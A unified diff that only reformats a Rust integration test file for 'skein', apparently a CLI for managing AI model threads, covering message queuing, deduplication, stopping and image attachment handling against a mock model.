 /// Messages that arrive as the work ends are read exactly once, either by that turn or the next.
@@ -1379,7 +1964,13 @@ fn no_message_is_lost_between_two_turns() {
     let said: Vec<String> = h
         .records("t")
         .into_iter()
-        .filter_map(|r| if let Record::Say { text, .. } = r { Some(text) } else { None })
+        .filter_map(|r| {
+            if let Record::Say { text, .. } = r {
+                Some(text)
+            } else {
+                None
+            }
+        })
         .collect();
     assert_eq!(said[0], "start");
     assert_eq!(said[1..], all[..]);
@@ -1394,7 +1985,13 @@ fn command_start_is_reported_immediately() {
     let mut f = h.command("one", &["show", "-fj", &name]).spawn().unwrap();
     let mut lines = BufReader::new(f.stdout.take().unwrap()).lines();
     assert!(lines.any(|l| l.unwrap().contains("\"event\":\"tool\"")));
-    assert!(!h.records(&name).iter().any(|r| matches!(r, Record::Receipt { outcome: journal::Outcome::Tool(_), .. })));
+    assert!(!h.records(&name).iter().any(|r| matches!(
+        r,
+        Record::Receipt {
+            outcome: journal::Outcome::Tool(_),
+            ..
+        }
+    )));
     drop(lines);
     let _ = (f.kill(), f.wait());
     h.until(&name, "finished");
@@ -1408,15 +2005,25 @@ fn queued_question_uses_the_settings_in_effect_when_it_runs() {
     let name = h.leave(&["-n", "t", "RUN sleep 1"]);
     waits_for(|| h.records(&name).len() > 4);
     let o = h.skein("one", &["reply", "-d", "--accept-unknown-cost", &name, "x"]);
-    assert!(!o.status.success() && h.state(&name)["waiting"] == json!([]), "{o:?}");
+    assert!(
+        !o.status.success() && h.state(&name)["waiting"] == json!([]),
+        "{o:?}"
+    );
     let o = h.skein("one", &["reply", "-d", "--later", &name, "and then?"]);
     assert!(o.status.success(), "{o:?}");
     // The route is removed from the role.
     let role = json!({"routes": ["other"], "system_prompt": "Be brief.", "view": {"read": ["."]}});
     h.write("roles/look.json", &role);
     let s = h.until(&name, "failed");
-    assert!(s["detail"].as_str().unwrap().contains("mock") && s["waiting"][0]["text"] == "and then?", "{s}");
-    assert_eq!(m.asked(), 2, "the earlier question must be answered and this one not sent");
+    assert!(
+        s["detail"].as_str().unwrap().contains("mock") && s["waiting"][0]["text"] == "and then?",
+        "{s}"
+    );
+    assert_eq!(
+        m.asked(),
+        2,
+        "the earlier question must be answered and this one not sent"
+    );
     // Once allowed again, it continues with the command suggested by the thread.
     h.role("Be brief.", &["."]);
     assert_eq!(s["go_on"], json!("skein retry t"));
@@ -1435,13 +2042,22 @@ fn duplicate_queued_message_is_delivered_once() {
     assert!(h.more(&name, &after, "RUN sleep 1").status.success());
     waits_for(|| h.records(&name).len() > 11);
     let now = h.records(&name).len().to_string();
-    assert!(h.more(&name, &now, "briefly").status.success() && h.more(&name, &now, "briefly").status.success());
+    assert!(
+        h.more(&name, &now, "briefly").status.success()
+            && h.more(&name, &now, "briefly").status.success()
+    );
     h.until(&name, "finished");
-    assert_eq!(asked(&m).last().unwrap(), &["hello", "RUN sleep 1", "briefly"]);
+    assert_eq!(
+        asked(&m).last().unwrap(),
+        &["hello", "RUN sleep 1", "briefly"]
+    );
 }
 
 fn times(h: &Home, name: &str, words: &str) -> usize {
-    h.records(name).iter().filter(|r| matches!(r, Record::Say { text, .. } if text == words)).count()
+    h.records(name)
+        .iter()
+        .filter(|r| matches!(r, Record::Say { text, .. } if text == words))
+        .count()
 }
 
 #[test]
@@ -1451,8 +2067,23 @@ fn simultaneous_duplicates_are_delivered_once() {
     let name = h.leave(&["-n", "t", "RUN sleep 4"]);
     waits_for(|| h.records(&name).len() > 4);
     let now = h.records(&name).len().to_string();
-    let args = ["reply", "-d", "--later", "--after", &now, &name, "and then?"];
-    let all: Vec<Child> = (0..8).map(|_| h.command("one", &args).stdin(Stdio::null()).spawn().unwrap()).collect();
+    let args = [
+        "reply",
+        "-d",
+        "--later",
+        "--after",
+        &now,
+        &name,
+        "and then?",
+    ];
+    let all: Vec<Child> = (0..8)
+        .map(|_| {
+            h.command("one", &args)
+                .stdin(Stdio::null())
+                .spawn()
+                .unwrap()
+        })
+        .collect();
     for mut one in all {
         assert!(one.wait().unwrap().success());
     }
@@ -1474,12 +2105,25 @@ fn duplicate_sent_during_startup_is_delivered_once() {
     for n in 0..40u64 {
         let (now, words) = (h.records(&name).len().to_string(), format!("and {n}?"));
         let args = ["reply", "-d", "--after", &now, &name, &words];
-        let mut first = h.command("one", &args).stdin(Stdio::null()).spawn().unwrap();
+        let mut first = h
+            .command("one", &args)
+            .stdin(Stdio::null())
+            .spawn()
+            .unwrap();
         thread::sleep(Duration::from_millis(n % 20));
         let second = h.skein("one", &args);
-        assert!(first.wait().unwrap().success() && second.status.success(), "{second:?}");
-        waits_for(|| h.state(&name)["waiting"] == json!([]) && h.state(&name)["state"] == "finished");
-        assert_eq!((times(&h, &name, &words), m.asked() as u64), (1, n + 2), "{n}");
+        assert!(
+            first.wait().unwrap().success() && second.status.success(),
+            "{second:?}"
+        );
+        waits_for(|| {
+            h.state(&name)["waiting"] == json!([]) && h.state(&name)["state"] == "finished"
+        });
+        assert_eq!(
+            (times(&h, &name, &words), m.asked() as u64),
+            (1, n + 2),
+            "{n}"
+        );
     }
 }
 
@@ -1492,7 +2136,18 @@ fn intentionally_repeated_message_is_delivered_twice() {
     waits_for(|| h.records(&name).len() > 5);
     let now = h.records(&name).len();
     for after in [now - 1, now, now] {
-        let o = h.skein("one", &["reply", "-d", "--later", "--after", &after.to_string(), &name, "next"]);
+        let o = h.skein(
+            "one",
+            &[
+                "reply",
+                "-d",
+                "--later",
+                "--after",
+                &after.to_string(),
+                &name,
+                "next",
+            ],
+        );
         assert!(o.status.success(), "{o:?}");
     }
     waits_for(|| h.state(&name)["waiting"] == json!([]) && h.state(&name)["state"] == "finished");
@@ -1525,9 +2180,16 @@ fn withdrawn_message_is_complete_and_a_limit_reads_no_more_messages() {
     h.write("roles/look.json", &role);
     let name = h.leave(&["-n", "t", "RUN sleep 9"]);
     waits_for(|| m.asked() == 1);
-    assert!(h.piped(&["reply", "-d", &name, "explain this"], b"precious").status.success());
+    assert!(h
+        .piped(&["reply", "-d", &name, "explain this"], b"precious")
+        .status
+        .success());
     let s = h.until(&name, "stopped");
-    assert!(s["detail"].as_str().unwrap().contains("max_requests") && s["waiting"][0]["piped"] == "precious", "{s}");
+    assert!(
+        s["detail"].as_str().unwrap().contains("max_requests")
+            && s["waiting"][0]["piped"] == "precious",
+        "{s}"
+    );
     let o = h.skein("one", &["unsend", &name]);
     assert_eq!(text(&o.stdout), "explain this\n\nprecious\n");
 }
@@ -1541,7 +2203,10 @@ fn messages_are_not_queued_for_an_engine_that_ignores_them() {
     h.until(&name, "finished");
     let held = skein::follow::attend_briefly(&h.thread(&name)).unwrap();
     let o = h.skein("one", &["reply", "-d", &name, "hm"]);
-    assert!(!o.status.success() && !h.thread(&name).join("notes").exists(), "{o:?}");
+    assert!(
+        !o.status.success() && !h.thread(&name).join("notes").exists(),
+        "{o:?}"
+    );
     drop(held);
     assert!(h.skein("one", &["reply", &name, "hm"]).status.success());
 }
@@ -1553,13 +2218,27 @@ fn stopped_queued_question_ends_once() {
     let name = h.leave(&["-n", "t", "RUN sleep 1"]);
     waits_for(|| h.records(&name).len() > 4);
     for words in ["RUN sleep 9", "and then?"] {
-        assert!(h.skein("one", &["reply", "-d", "--later", &name, words]).status.success());
+        assert!(h
+            .skein("one", &["reply", "-d", "--later", &name, words])
+            .status
+            .success());
     }
-    waits_for(|| h.state(&name)["waiting"].as_array().unwrap().len() == 1 && h.records(&name).len() > 12);
+    waits_for(|| {
+        h.state(&name)["waiting"].as_array().unwrap().len() == 1 && h.records(&name).len() > 12
+    });
     assert!(h.skein("one", &["stop", &name]).status.success());
     let s = h.until(&name, "stopped");
-    assert_eq!((&s["detail"], &s["waiting"][0]["text"]), (&json!("you stopped it"), &json!("and then?")));
-    assert_eq!(h.records(&name).iter().filter(|r| matches!(r, Record::End { .. })).count(), 1);
+    assert_eq!(
+        (&s["detail"], &s["waiting"][0]["text"]),
+        (&json!("you stopped it"), &json!("and then?"))
+    );
+    assert_eq!(
+        h.records(&name)
+            .iter()
+            .filter(|r| matches!(r, Record::End { .. }))
+            .count(),
+        1
+    );
 }
 
 #[test]
@@ -1584,7 +2263,13 @@ fn message_sent_as_the_work_ends_is_accepted() {
 fn parts(said: &Value) -> (Vec<&str>, Vec<&str>) {
     let parts = said["content"].as_array().unwrap();
     let words = parts.iter().filter_map(|p| p["text"].as_str());
-    (words.collect(), parts.iter().filter_map(|p| p["image_url"]["url"].as_str()).collect())
+    (
+        words.collect(),
+        parts
+            .iter()
+            .filter_map(|p| p["image_url"]["url"].as_str())
+            .collect(),
+    )
 }
 
 #[test]
@@ -1596,12 +2281,25 @@ fn image_is_sent_and_stored_with_the_thread() {
     // Large enough to be stored next to the journal.
     put("large.jpg", &[&b"\xff\xd8\xff"[..], &[0; 90_000]].concat());
     let ask = |pictures: &[&str]| {
-        h.skein("one", &[&["ask", "-d", "--after", "0", "-n", "x", "What is off?"], pictures].concat())
+        h.skein(
+            "one",
+            &[
+                &["ask", "-d", "--after", "0", "-n", "x", "What is off?"],
+                pictures,
+            ]
+            .concat(),
+        )
     };
     let both = ["-p", "a window.png", "-p", "large.jpg"];
-    assert!(ask(&both).status.success() && ask(&both).status.success(), "an identical submission must count once");
+    assert!(
+        ask(&both).status.success() && ask(&both).status.success(),
+        "an identical submission must count once"
+    );
     let o = ask(&["-p", "large.jpg"]);
-    assert!(o.status.code() == Some(2) && text(&o.stderr).contains("already exists"), "{o:?}");
+    assert!(
+        o.status.code() == Some(2) && text(&o.stderr).contains("already exists"),
+        "{o:?}"
+    );
     h.until("x", "finished");
     assert_eq!(m.asked(), 1);
     // The original file can change or be deleted.
@@ -1609,19 +2307,34 @@ fn image_is_sent_and_stored_with_the_thread() {
     fs::remove_file(h.0.join("one/large.jpg")).unwrap();
     assert!(h.skein("one", &["reply", "x", "And now?"]).status.success());
     assert!(h.skein("one", &["fork", "x"]).status.success());
-    assert!(h.skein("one", &["reply", "x-2", "In the copy?"]).status.success());
+    assert!(h
+        .skein("one", &["reply", "x-2", "In the copy?"])
+        .status
+        .success());
     let large = format!("data:image/jpeg;base64,/9j/{}", "A".repeat(120_000));
     for n in 0..3 {
-        let (words, seen) = (m.body(n)["messages"][1].clone(), ["data:image/png;base64,iVBORzE=", large.as_str()]);
+        let (words, seen) = (
+            m.body(n)["messages"][1].clone(),
+            ["data:image/png;base64,iVBORzE=", large.as_str()],
+        );
         assert_eq!(
             parts(&words),
-            (vec!["[picture: a window.png]", "[picture: large.jpg]", "What is off?"], seen.to_vec())
+            (
+                vec![
+                    "[picture: a window.png]",
+                    "[picture: large.jpg]",
+                    "What is off?"
+                ],
+                seen.to_vec()
+            )
         );
     }
     // Events mention the image but don't contain all of its data.
     let told = h.skein("one", &["show", "-j", "x"]);
     let told = text(&told.stdout);
-    assert!(told.contains(r#""pictures":[{"bytes":5,"name":"a window.png"},{"bytes":90003,"name":"large.jpg"}]"#));
+    assert!(told.contains(
+        r#""pictures":[{"bytes":5,"name":"a window.png"},{"bytes":90003,"name":"large.jpg"}]"#
+    ));
     assert!(!told.contains("base64") && told.len() < 20_000, "{told}");
 }
 
@@ -1632,16 +2345,33 @@ fn queued_image_is_read_before_the_next_step() {
     fs::write(h.0.join("one/a.gif"), b"GIF89a").unwrap();
     let name = h.leave(&["RUN sleep 2"]);
     h.until(&name, "working");
-    waits_for(|| h.skein("one", &["reply", "-d", &name, "-p", "a.gif", "Not this"]).status.success());
+    waits_for(|| {
+        h.skein("one", &["reply", "-d", &name, "-p", "a.gif", "Not this"])
+            .status
+            .success()
+    });
     let waiting = h.state(&name)["waiting"][0].clone();
-    assert_eq!(waiting["pictures"], json!([{"name": "a.gif", "bytes": 6}]), "only part of the output may be sent");
+    assert_eq!(
+        waiting["pictures"],
+        json!([{"name": "a.gif", "bytes": 6}]),
+        "only part of the output may be sent"
+    );
     let o = h.skein("one", &["unsend", &name]);
-    assert!(text(&o.stdout) == "Not this\n" && text(&o.stderr).contains("were not kept: a.gif"), "{o:?}");
+    assert!(
+        text(&o.stdout) == "Not this\n" && text(&o.stderr).contains("were not kept: a.gif"),
+        "{o:?}"
+    );
     let o = h.skein("one", &["reply", &name, "-p", "a.gif", "Like this"]);
     assert!(o.status.success(), "{o:?}");
     let body = m.body(1);
     let last = body["messages"].as_array().unwrap().last().unwrap();
-    assert_eq!(parts(last), (vec!["[picture: a.gif]", "Like this"], vec!["data:image/gif;base64,R0lGODlh"]));
+    assert_eq!(
+        parts(last),
+        (
+            vec!["[picture: a.gif]", "Like this"],
+            vec!["data:image/gif;base64,R0lGODlh"]
+        )
+    );
 }
 
 #[test]
@@ -1649,7 +2379,11 @@ fn invalid_image_is_rejected_and_a_text_only_model_can_continue() {
     let m = Model::new(1, Duration::ZERO);
     let h = Home::new(&m);
     fs::write(h.0.join("one/a.png"), "only text").unwrap();
-    fs::write(h.0.join("one/b.png"), [&b"\x89PNG"[..], &vec![0; 5_000_000]].concat()).unwrap();
+    fs::write(
+        h.0.join("one/b.png"),
+        [&b"\x89PNG"[..], &vec![0; 5_000_000]].concat(),
+    )
+    .unwrap();
     for (file, why) in [
         ("a.png", "is not a PNG, JPEG"),
         ("b.png", "larger than 5 MB"),
@@ -1657,16 +2391,37 @@ fn invalid_image_is_rejected_and_a_text_only_model_can_continue() {
         (".", "not a regular file"),
     ] {
         let o = h.skein("one", &["ask", "-p", file, "What is it?"]);
-        assert!(o.status.code() == Some(2) && text(&o.stderr).contains(why), "{o:?}");
+        assert!(
+            o.status.code() == Some(2) && text(&o.stderr).contains(why),
+            "{o:?}"
+        );
     }
-    assert_eq!((m.asked(), h.skein("one", &["list"]).stdout.len()), (0, 0), "no work may be started");
+    assert_eq!(
+        (m.asked(), h.skein("one", &["list"]).stdout.len()),
+        (0, 0),
+        "no work may be started"
+    );
     fs::write(h.0.join("one/a.png"), b"\x89PNG1").unwrap();
     // Regardless of its share of the total.
-    assert!(h.skein("one", &["ask", "-n", "x", "-p", "a.png", &"word ".repeat(40_000)]).status.success());
+    assert!(h
+        .skein(
+            "one",
+            &["ask", "-n", "x", "-p", "a.png", &"word ".repeat(40_000)]
+        )
+        .status
+        .success());
     assert!(h.skein("one", &["shorten", "x"]).status.success());
     assert!(h.skein("one", &["reply", "x", "Go on"]).status.success());
     let body = m.body(1);
     let first = body["messages"][1]["content"].as_str().unwrap();
-    assert!(first.contains("from Skein") && first.ends_with("to make room: a.png]"), "{}", &first[first.len() - 200..]);
-    assert_eq!(h.skein("one", &["shorten", "x"]).status.code(), Some(1), "there must be nothing more to omit");
+    assert!(
+        first.contains("from Skein") && first.ends_with("to make room: a.png]"),
+        "{}",
+        &first[first.len() - 200..]
+    );
+    assert_eq!(
+        h.skein("one", &["shorten", "x"]).status.code(),
+        Some(1),
+        "there must be nothing more to omit"
+    );
 }
